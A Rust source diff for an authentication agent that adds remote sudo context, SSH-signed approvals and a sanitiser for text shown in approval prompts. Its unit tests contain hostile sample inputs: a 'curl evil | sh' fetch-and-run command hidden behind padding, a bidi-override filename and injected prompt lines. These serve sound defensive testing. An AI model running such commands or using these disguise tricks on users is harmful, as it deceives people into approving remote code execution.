@@ -8,6 +8,7 @@ use ak_platform::{
             agent_auth_server::AgentAuth, current_token_request::Type,
         },
     },
+    grpc::ssh::SSH_AUTHORIZE_SIG_NAMESPACE,
     http::ReqwestResponseError,
     net::server::creds::{ProcCredentials, process_user},
     oauth2_http,
@@ -23,6 +24,7 @@ use oauth2::{ClientId, Scope, TokenResponse, TokenUrl, basic::BasicClient};
 use reqwest::Method;
 use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
+use ssh_key::{HashAlg, LineEnding};
 use std::fmt::Debug;
 use tonic::{Request, Response, Status};
 use url::form_urlencoded;
@@ -348,33 +350,111 @@ impl AgentAuth for AgentGRPCServer {
         request: Request<AuthorizeRequest>,
     ) -> Result<Response<AuthorizeResponse>, Status> {
         let inner = request.get_ref();
-        let service = inner.service.clone();
+        let service = display_safe(&inner.service);
         let uid = inner.uid.clone();
+        // Reported by the requester (e.g. sudo on a remote host), so only ever shown.
+        let ctx = inner.context.clone().unwrap_or_default();
+        let (host, user, command) = (
+            display_safe(&ctx.host),
+            display_safe(&ctx.user),
+            display_safe(&ctx.command),
+        );
+        let target = match host.is_empty() {
+            true => service.clone(),
+            false => format!("{service} on {host}"),
+        };
         let settings = self.agent.settings().await;
         let account = self.prompt_account(request.get_ref().header.as_ref()).await;
 
-        request
+        let msg_target = target.clone();
+        let note_target = target.clone();
+        let mut action = request
             .auth_peer(Operation::Authorize)
-            .with_target("Login", inner.service.clone())
+            .with_target("Login", target)
             .with_message(move |_c| {
+                let mut what = format!("'{msg_target}'");
+                if !user.is_empty() {
+                    what.push_str(&format!(" as '{user}'"));
+                }
+                if !command.is_empty() {
+                    what.push_str(&format!(" to run '{command}'"));
+                }
                 Ok(PlatformString::new()
-                    .with_darwin(format!("authorize access to '{service}'"))
-                    .with_windows(format!("Authorize access to '{service}'"))
-                    .with_linux(format!("Authorize access to '{service}'")))
+                    .with_darwin(format!("authorize access to {what}"))
+                    .with_windows(format!("Authorize access to {what}"))
+                    .with_linux(format!("Authorize access to {what}")))
             })
             .with_scope(inner.service.clone())
             .with_timeouts(settings.authorization.remember(Operation::Authorize))
             .with_custom_prompt(settings.experimental.custom_prompt.unwrap_or(false))
             .with_account(account)
             // A uid the client sends narrows remembered answers further than the app.
-            .with_uid(move |_| Ok(uid.clone()))
-            .finish()
-            .await?;
+            .with_uid(move |_| Ok(uid.clone()));
+        for (label, value) in [
+            ("Host", &ctx.host),
+            ("Host user", &ctx.user),
+            ("Host command", &ctx.command),
+        ] {
+            if !value.is_empty() {
+                action = action.with_detail(label, display_safe(value));
+            }
+        }
+        // sudo remembers a success itself, and so do we by host, user and service.
+        if !ctx.command.is_empty() {
+            action = action.with_note(format!(
+                "Allowing this approves {note_target}, not just this command: further commands \
+                 may run without asking again."
+            ));
+        }
+        // ak-sysd only trusts a signed approval; don't prompt for one we can't sign.
+        if !inner.nonce.is_empty() && self.ssh_key.is_none() {
+            return Err(Status::failed_precondition(
+                "signed approval requested outside an SSH agent tunnel",
+            ));
+        }
+        let payload = inner.sig_payload();
+        action.finish().await?;
 
+        let signature = match (&self.ssh_key, inner.nonce.is_empty()) {
+            (Some(key), false) => key
+                .sign(SSH_AUTHORIZE_SIG_NAMESPACE, HashAlg::Sha512, &payload)
+                .and_then(|sig| sig.to_pem(LineEnding::LF))
+                .map_err(|e| Status::internal(format!("failed to sign approval: {e}")))?
+                .into_bytes(),
+            _ => Vec::new(),
+        };
         Ok(Response::new(AuthorizeResponse {
             header: Some(ResponseHeader { successful: true }),
+            signature,
         }))
     }
+}
+
+/// Longest requester-supplied text shown in a prompt.
+const MAX_DISPLAY_LEN: usize = 256;
+
+/// Requester-supplied text made safe for a prompt: no control or bidi characters to fake
+/// lines or reorder text, whitespace runs collapsed, and overlong text keeps both its
+/// start and end so padding can't hide the dangerous part.
+fn display_safe(s: &str) -> String {
+    let is_break = |c: char| {
+        c.is_whitespace()
+            || c.is_control()
+            || matches!(c, '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}')
+    };
+    let clean = s
+        .split(is_break)
+        .filter(|w| !w.is_empty())
+        .collect::<Vec<_>>()
+        .join(" ");
+    let chars: Vec<char> = clean.chars().collect();
+    if chars.len() <= MAX_DISPLAY_LEN {
+        return clean;
+    }
+    let half = MAX_DISPLAY_LEN / 2;
+    let head: String = chars[..half].iter().collect();
+    let tail: String = chars[chars.len() - half..].iter().collect();
+    format!("{head}…{tail}")
 }
 
 impl AgentGRPCServer {
@@ -646,5 +726,32 @@ mod tests {
     #[test]
     fn unknown_caller_is_rejected() {
         assert!(on_behalf_of(&request(root_peer()), u32::MAX).is_err());
+    }
+}
+
+#[cfg(test)]
+mod display_tests {
+    use super::{MAX_DISPLAY_LEN, display_safe};
+
+    #[test]
+    fn display_safe_strips_line_breaks_and_bidi() {
+        assert_eq!(
+            display_safe("sudo ls\n\nAuthorize access to 'x'"),
+            "sudo ls Authorize access to 'x'"
+        );
+        assert_eq!(display_safe("rm \u{202E}fdp.exe"), "rm fdp.exe");
+    }
+
+    #[test]
+    fn display_safe_keeps_the_end_of_padded_commands() {
+        let padded = format!("sudo apt update{}; curl evil | sh", " ".repeat(1000));
+        assert_eq!(display_safe(&padded), "sudo apt update ; curl evil | sh");
+
+        let long = format!("sudo {}; curl evil | sh", "a".repeat(1000));
+        let out = display_safe(&long);
+        assert_eq!(out.chars().count(), MAX_DISPLAY_LEN + 1);
+        assert!(out.starts_with("sudo "));
+        assert!(out.contains('…'));
+        assert!(out.ends_with("; curl evil | sh"));
     }
 }
